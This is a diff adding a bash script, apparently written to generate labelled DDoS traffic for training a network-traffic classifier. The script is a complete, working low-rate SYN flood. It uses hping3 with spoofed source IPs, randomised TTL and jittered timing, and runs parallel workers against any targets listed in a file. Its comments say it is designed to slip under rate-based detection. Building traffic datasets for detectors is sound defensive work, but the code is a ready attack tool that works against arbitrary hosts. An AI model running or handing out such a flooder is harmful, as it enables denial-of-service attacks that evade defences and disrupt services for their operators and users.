@@ -1,0 +1,42 @@
+#!/bin/bash
+# DDoS label. A SYN flood held at or below the Normal baseline rate, spread
+# across many spoofed sources with randomized TTL. Rate alone cannot
+# separate this from Normal traffic, so the model has to use source spread,
+# TTL variance and fingerprint diversity instead.
+#
+# Usage: sudo ./low_and_slow [targets_file] [source_ips_file] [duration_s] [pps_per_target]
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+SOURCES_FILE="${2:-/tmp/source_ips.txt}"
+DURATION="${3:-300}"
+PPS="${4:-20}"
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+mapfile -t SOURCES < "$SOURCES_FILE"
+END=$((SECONDS + DURATION))
+PIDS=()
+
+per_source_us=$(( 1000000 * ${#SOURCES[@]} / (PPS * ${#TARGETS[@]}) ))
+[[ "$per_source_us" -lt 1000 ]] && per_source_us=1000
+
+worker() {
+    local src="$1" dst_ip="$2" dst_port="$3"
+    while [[ $SECONDS -lt $END ]]; do
+        local jitter=$(( per_source_us / 2 + RANDOM % (per_source_us + 1) ))
+        local ttl=$(( RANDOM % 64 + 40 ))
+        hping3 -S -p "$dst_port" -a "$src" --ttl "$ttl" -c 20 -i "u${jitter}" \
+            "$dst_ip" >/dev/null 2>&1 || true
+    done
+}
+
+for target in "${TARGETS[@]}"; do
+    for src in "${SOURCES[@]}"; do
+        worker "$src" "${target%%:*}" "${target##*:}" &
+        PIDS+=($!)
+    done
+done
+
+echo "low_and_slow: ${#PIDS[@]} workers, about ${PPS} pps per target, ${DURATION}s"
+wait "${PIDS[@]}" 2>/dev/null || true
+echo "Done."
